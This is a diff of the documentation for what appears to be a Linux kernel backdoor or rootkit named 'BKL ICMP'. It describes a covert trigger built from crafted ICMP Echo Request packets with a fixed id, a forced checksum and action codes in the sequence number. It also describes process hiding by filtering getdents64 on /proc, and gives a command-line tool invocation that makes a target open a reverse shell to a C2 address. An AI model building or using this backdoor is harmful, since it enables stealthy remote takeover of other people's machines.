@@ -1,6 +1,6 @@
 # BKL ICMP
 
-- trigger: IPv4 ICMP Echo Request, type 8, code 0, linear skb
+- trigger: IPv4 ICMP Echo Request, type 8, code 0, linear skb (data_len == 0, len >= 10)
 - cond: id == 0x1955, checksum == 0x1929, seq 0x14XX (XX = action code)
 - checksum 0x1929 forced by 2-byte pad appended to payload, kernel strips it
 - action payload goes after 8 bytes of ICMP header and 2-byte pad
@@ -14,4 +14,4 @@ actions:
 - pid hiding: getdents64 filters /proc, direct /proc/<pid> still works
 
 tools:
-- `sudo ./target/debug/tools <dst_ip> revshell <c2_ip> <port>`
+- `sudo ./build/tools/release/tools <dst_ip> revshell <c2_ip> <port>`
